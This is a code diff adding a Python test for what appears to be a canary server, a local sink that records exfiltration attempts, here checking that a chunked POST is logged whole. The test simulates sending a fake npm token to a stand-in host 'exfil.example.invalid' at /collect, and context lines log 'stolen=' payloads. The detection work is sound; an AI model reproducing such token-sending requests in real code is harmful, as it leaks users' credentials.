@@ -85,3 +85,27 @@ def test_catch_all_mints_a_leaf_per_hostname_and_logs_hellos(tmp_path):
         ("webhook.example.com", "webhook.example.com", b"stolen=webhook.example.com"),
     ]
     assert log.read_text(encoding="utf-8").count("\n") == 4
+
+
+def test_a_chunked_body_is_logged_whole_and_the_connection_stays_in_step(tmp_path):
+    """Node's http client chunks a body sent without Content-Length; the sink must read it (a stolen
+    token sent that way was logged as an empty POST before), and a keep-alive connection must not
+    read the rest of a body as the next request."""
+    import http.client
+
+    with CanaryServer(log_path=tmp_path / "requests.jsonl") as canary:
+        conn = http.client.HTTPConnection("127.0.0.1", canary.http_port, timeout=5)
+        conn.putrequest("POST", "/collect")
+        conn.putheader("Host", "exfil.example.invalid")
+        conn.putheader("Transfer-Encoding", "chunked")
+        conn.endheaders()
+        for piece in (b'{"token":"npm_', b'AbCdEf0123456789"}'):
+            conn.send(f"{len(piece):x}\r\n".encode() + piece + b"\r\n")
+        conn.send(b"0\r\n\r\n")
+        assert conn.getresponse().read() == b'{"status":"ok"}'
+        conn.request("GET", "/next", headers={"Host": "exfil.example.invalid"})
+        assert conn.getresponse().status == 200
+        conn.close()
+    first, second = canary.hits
+    assert first["body"] == b'{"token":"npm_AbCdEf0123456789"}' and first["body_bytes"] == 32
+    assert second["method"] == "GET" and second["path"] == "/next" and second["body_bytes"] == 0
